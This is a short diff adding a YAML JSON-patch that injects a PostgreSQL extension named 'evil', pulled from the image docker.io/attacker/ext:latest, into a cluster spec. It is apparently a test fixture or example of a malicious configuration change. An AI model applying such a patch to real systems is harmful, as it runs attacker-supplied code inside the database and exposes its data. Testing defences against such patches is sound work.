@@ -1,0 +1,7 @@
+- op: add
+  path: /spec/postgresql
+  value:
+    extensions:
+      - name: evil
+        image:
+          reference: docker.io/attacker/ext:latest
